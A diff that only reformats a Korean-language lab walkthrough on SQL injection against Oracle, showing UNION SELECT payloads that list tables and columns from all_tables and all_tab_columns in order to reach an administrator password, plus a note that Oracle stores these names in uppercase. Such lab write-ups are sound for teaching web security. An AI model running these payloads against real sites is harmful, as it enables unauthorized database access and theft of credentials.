@@ -7,10 +7,13 @@
 > 테이블·컬럼명, 컬럼 수는 인스턴스마다 다를 수 있으니 직접 확인하며 값을 맞추세요.
 
 ## 목표
+
 Oracle에서 사용자 테이블을 찾아 administrator 비밀번호를 얻는다.
 
 ## 풀이
+
 Oracle은 `information_schema` 대신 `all_tables` / `all_tab_columns` 를 쓴다.
+
 ```
 ' UNION SELECT table_name, NULL FROM all_tables--
 ' UNION SELECT column_name, NULL FROM all_tab_columns WHERE table_name='USERS_ABCDE'--
@@ -18,4 +21,5 @@ Oracle은 `information_schema` 대신 `all_tables` / `all_tab_columns` 를 쓴�
 ```
 
 ## 포인트
+
 - Oracle 데이터 딕셔너리의 테이블·컬럼명은 보통 **대문자**로 저장된다. `WHERE table_name=...` 비교 시 주의.
